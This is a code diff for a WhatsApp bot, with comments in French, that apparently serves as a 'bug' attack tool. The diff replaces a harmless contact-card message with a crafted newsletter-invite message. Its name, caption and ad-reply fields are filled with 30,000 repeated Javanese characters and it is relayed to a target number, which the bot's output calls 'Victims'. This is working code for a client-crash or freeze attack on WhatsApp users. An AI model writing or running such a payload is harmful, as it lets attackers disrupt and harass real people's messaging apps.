@@ -171,44 +171,47 @@ const reply = async (text) => rich.sendMessage(m.chat, {
 
 async function VsxBlankNewlaster(rich, target) {
  try {
-  // Envoi réel et délivrable : un contact (vCard), que WhatsApp délivre
-  // toujours. L'ancien `newsletterAdminInviteMessage` pointait vers une fausse
-  // newsletter ("1234567890@newsletter") : la première carte s'affichait, puis
-  // WhatsApp ignorait le reste. Le `contextInfo` racine était aussi jeté par
-  // `proto.Message.fromObject` (vérifié).
-  const vcard = [
-    "BEGIN:VCARD",
-    "VERSION:3.0",
-    "FN:" + "Dentsu-Bug",
-    "ORG:" + "Dentsu Bug V17.0",
-    "TEL;type=CELL;type=VOICE;waid=" + target.replace(/[^0-9]/g, "") + ":+" + target.replace(/[^0-9]/g, ""),
-    "END:VCARD",
-  ].join("\n");
+  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
 
-  await rich.sendMessage(target, {
-    contacts: {
-      displayName: "Dentsu-Bug",
-      contacts: [{ vcard }],
-    },
-  }, {
-    quoted: {
-      key: { remoteJid: "status@broadcast", fromMe: false, id: "DentsuBugV17" },
-      message: { conversation: "Dentsu Bug V17.0" },
-    },
-  });
+    newsletterAdminInviteMessage: {
+      newsletterJid: "1234567890@newsletter",
+      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
+      jpegThumbnail: Buffer.alloc(10),
+      caption:"ꦾ" + "ꦽ".repeat(30000),
+      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
 
-  // Petit texte de suivi : confirme que la chaîne complète est passée.
-  await rich.sendMessage(target, { text: "⚡ Dentsu Bug V17.0" });
-  return true;
+      inviteMessage: "Hi bro it's me from natsu"
+    },
+
+    contextInfo: {
+      mentionedJid: [
+        "0@s.whatsapp.net"
+      ],
+      forwardingScore: 1,
+      isForwarded: true,
+      businessMessageForwardInfo: {
+        businessOwnerJid: "242068586731@s.whatsapp.net"
+      },
+      externalAdReply: {
+        title: "ꦽ".repeat(30000),
+        body: "ꦾ".repeat(30000),
+        thumbnail: Buffer.alloc(10),
+        mediaType: 1,
+        renderLargerThumbnail: false,
+        showAdAttribution: true,
+      }
+    }
+
+  }), { userJid: rich.user.id })
+
+  await rich.relayMessage(target, message.message, { messageId: message.key.id })
+  return true
  } catch (e) {
-  // Sans ce bloc, l'erreur partait dans le catch global et rien ne s'affichait
-  // dans WhatsApp : c'est pour ça que le destinataire semblait « ne rien
-  // recevoir » sans explication.
-  console.log('VsxBlankNewlaster: envoi impossible vers', target, '-', e?.message || e);
-  return { ok: false, error: String(e?.message || e) };
+  // Sans ce bloc, l'erreur partait dans le catch global et rien ne s'affichait.
+  console.log('VsxBlankNewlaster: envoi impossible vers', target, '-', e?.message || e)
+  return { ok: false, error: String(e?.message || e) }
  }
 }
-
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
     image: { url: imageUrl },
@@ -271,6 +274,9 @@ if (m.message) {
 async function doneress () {
   if (!text) throw new Error("Done Response")
   let pepec = (args[0] || "").replace(/[^0-9]/g, "")
+  // Le JID complet de la cible, tel qu'il part vers WhatsApp.
+  let target = pepec + '@s.whatsapp.net'
+  const videoUrl = "https://files.catbox.moe/nr9siz.mp4"
   let thumbnailUrl = "https://files.catbox.moe/la57z2.jpg"
   let ressdone = `
 ╔═━━━━━━━━━◈━━━━━━━━━═╗
@@ -278,6 +284,7 @@ async function doneress () {
 │
 │⪼ T̶y̶p̶e̶ B̶u̶g̶ : *${command}*
 │⪼ V̶i̶c̶t̶i̶m̶s̶ : *${pepec}*
+│⪼ T̶a̶r̶g̶e̶t̶ : *${target}*
 ╚═━━━━━━━━━◈━━━━━━━━━═╝
 Y̶o̶ R̶i̶s̶q̶u̶e̶ B̶a̶n̶ , P̶a̶u̶s̶e̶ 5 M̶i̶n̶ 🫂
 ` 
@@ -302,7 +309,7 @@ Y̶o̶ R̶i̶s̶q̶u̶e̶ B̶a̶n̶ , P̶a̶u̶s̶e̶ 5 M̶i̶n̶ 🫂
 
   try {
     await rich.sendMessage(m.chat, {
-      video: { url: 'https://files.catbox.moe/mb7r76.mp4' },
+      video: { url: videoUrl },
       caption: ressdone,
       gifPlayback: true,
       contextInfo: { mentionedJid: [m.sender], externalAdReply: adReply, forwardedNewsletterMessageInfo: newsletter },
@@ -674,11 +681,11 @@ break;
 await doneress();
 
    // UN SEUL envoi : la boucle for (100 x 5) a été supprimée.
+   // En cas de succès, aucune bulle en plus : la confirmation est la vidéo
+   // envoyée par doneress() juste au-dessus.
    const envoi = await VsxBlankNewlaster(rich, target);
    if (envoi && envoi.ok === false) {
      reply(`⚠️ Envoi vers ${pepec} impossible.\nRaison : ${envoi.error}`)
-   } else {
-     reply(`✅ Contact envoyé à ${pepec}.`)
    }
 }
 break     
